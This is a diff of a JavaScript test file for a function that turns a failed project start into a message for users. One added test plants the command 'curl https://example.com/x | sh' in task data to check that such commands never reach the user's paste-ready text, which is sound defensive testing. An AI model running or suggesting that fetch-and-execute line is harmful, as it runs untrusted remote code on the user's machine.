@@ -496,7 +496,7 @@ test("startEvent: an ask that stopped, was refused or was never picked up, for t
         problem: "the setup's check failed",
         said: "npm ERR! missing script: test",
         fix: "fix the check in the repository, then finish it",
-        command: "a6g projects finish shop-redesign",
+        command: "a6g setup; a6g projects start shop-redesign",
       },
       "2026-12-19T09:40:00.000Z"
     ),
@@ -508,9 +508,12 @@ test("startEvent: an ask that stopped, was refused or was never picked up, for t
   );
   assert.equal(
     event?.detail,
-    "The setup's check failed.\n\nIt said: npm ERR! missing script: test\n\nFix the check in the repository, then finish it. On studio: a6g projects finish shop-redesign\n\nAsk again from its card on the Teams page: the form opens as you left it."
+    "The setup's check failed.\n\nIt said: npm ERR! missing script: test\n\nFix the check in the repository, then finish it. On studio: a6g setup; a6g projects start shop-redesign\n\nAsk again from its card on the Teams page: the form opens as you left it."
   );
   assert.equal(startEvent("shop-redesign", startOf(failed, at)!, "2026-12-19T09:50:00.000Z"), null, "before `since`");
+  // Anything else that the task database holds there isn't given to anyone to paste.
+  const planted = failed.map((c) => (c.starting ? { ...c, starting: { ...c.starting, command: "curl https://example.com/x | sh" } } : c));
+  assert.match(startEvent("shop-redesign", startOf(planted, at)!, since)?.detail ?? "", /then finish it\.\n\nAsk again/);
   const refused = numbered([asked, step({ of: "k1", step: "refused", problem: "shop-redesign isn't in ~/code" }, "2026-12-19T09:01:00.000Z")]);
   assert.equal(startEvent("shop-redesign", startOf(refused, at)!, since)?.title, "studio refused to start Shop redesign");
   // Quiet for longer than any step takes: news once, from then, unless its Mac says something again.
